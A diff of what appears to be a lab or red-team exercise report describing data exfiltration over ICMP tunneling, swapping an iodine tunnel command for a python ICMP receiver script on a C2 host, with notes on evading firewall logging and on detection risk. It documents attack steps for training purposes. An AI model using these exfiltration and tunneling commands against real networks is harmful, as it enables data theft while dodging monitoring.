@@ -78,7 +78,7 @@ Data compressed using `& "C:\Program Files\7-Zip/7z.exe" a enum.7z enum.ps1`
 - Would simply just put `7z a enum.7z enum.ps1` if it did.
 
 ### Phase 3: Exfiltration
-**Method:** ICMP Tunneling via `iodine`
+**Method:** ICMP Tunneling via `python`
 **Justification:** ICMP traffic is often allowed for network diagnostics and is rarely logged in detail by perimeter firewalls, unlike HTTP/HTTPS.
 
 **Detection Risk:**
@@ -86,11 +86,15 @@ High volume of ICMP echo requests with large payloads may trigger IDS signatures
 
 **Verification on C2:**
 ```bash
-$ iodined -f -n -P [password] 192.168.50.10:53 data.7z
-[+] Tunnel established
-[+] Transferred 45KB
+$ sudo python3 icmp_receive.py
+Listening for ICMP from 10.0.17.57
+Received chunk 1/1
+All chunks received.
+
 $ ls -l data.7z
--rw-r--r-- 1 user user 45000 Oct 12 14:22 data.7z
+-rw-rw-r-- 1 champuser champuser 269 Oct 5 17:26 enum1.7z
+<img width="295" height="417" alt="image" src="https://github.com/user-attachments/assets/cec1cf0f-c587-4a8d-a64d-fc8add0478ca" />
+
 ```
 
 ### Phase 4: Privilege Escalation
